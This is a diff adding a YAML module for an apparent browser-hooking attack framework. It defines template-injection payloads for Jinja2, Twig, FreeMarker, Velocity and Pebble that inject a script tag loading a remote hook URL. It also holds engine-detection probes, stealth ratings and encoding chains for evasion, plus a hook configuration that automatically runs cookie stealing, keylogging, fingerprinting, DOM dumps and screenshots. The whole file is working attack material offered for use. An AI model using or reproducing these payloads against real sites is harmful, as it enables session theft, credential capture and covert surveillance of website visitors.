@@ -1,0 +1,104 @@
+name: SSTI to JavaScript
+description: Server-Side Template Injection payloads that render JavaScript in browser for hook loading
+type: injection
+version: "1.0"
+
+payload:
+  variants:
+    - name: jinja2_script_tag
+      engine: jinja2
+      code: "{{ ''.__class__.__mro__[1].__subclasses__() | map('string') | join('') }}{{config}}{% raw %}<script src=\"{hook_url}\"></script>{% endraw %}"
+      context: [template_expression]
+      stealth: low
+
+    - name: jinja2_raw_output
+      engine: jinja2
+      code: "{% set x = '<script src=\"{hook_url}\"></script>' %}{{ x | safe }}"
+      context: [template_expression]
+      stealth: medium
+
+    - name: twig_script_inject
+      engine: twig
+      code: "{{'{{'}} '<script src=\"{hook_url}\"></script>' | raw {{'}}'}}"
+      context: [template_expression]
+      stealth: medium
+
+    - name: twig_filter_bypass
+      engine: twig
+      code: "{{'{{' }} ['<script src=\"{hook_url}\"></script>'] | join | raw {{'}}'}}"
+      context: [template_expression]
+      stealth: high
+
+    - name: freemarker_assign
+      engine: freemarker
+      code: '<#assign hook="<script src=\\\"${hook_url}\\\"></script>">${hook?no_esc}'
+      context: [template_expression]
+      stealth: medium
+
+    - name: freemarker_exec
+      engine: freemarker
+      code: '${"<script src=\\"${hook_url}\\"></script>"?no_esc}'
+      context: [template_expression]
+      stealth: low
+
+    - name: velocity_evaluate
+      engine: velocity
+      code: '#set($x="<script src=\"{hook_url}\"></script>")$x'
+      context: [template_expression]
+      stealth: medium
+
+    - name: velocity_include
+      engine: velocity
+      code: '#evaluate("<script src=\"{hook_url}\"></script>")'
+      context: [template_expression]
+      stealth: low
+
+    - name: pebble_raw
+      engine: pebble
+      code: '{% raw %}<script src="{hook_url}"></script>{% endraw %}'
+      context: [template_expression]
+      stealth: medium
+
+    - name: pebble_verbatim
+      engine: pebble
+      code: '{% verbatim %}<script src="{hook_url}"></script>{% endverbatim %}'
+      context: [template_expression]
+      stealth: medium
+
+  detection_payloads:
+    - engine: jinja2
+      probe: "{{7*7}}"
+      expected: "49"
+    - engine: twig
+      probe: "{{7*'7'}}"
+      expected: "49"
+    - engine: freemarker
+      probe: "${7*7}"
+      expected: "49"
+    - engine: velocity
+      probe: "#set($x=7*7)$x"
+      expected: "49"
+    - engine: pebble
+      probe: "{{7*7}}"
+      expected: "49"
+
+  encoding_chains:
+    - [plain]
+    - [html_entities]
+    - [unicode_escape]
+    - [url_encode]
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 60
+      module: recon/dom_dump
+    - delay: 120
+      module: spy/screenshot
+
+  persistence: false
+  evasion: true
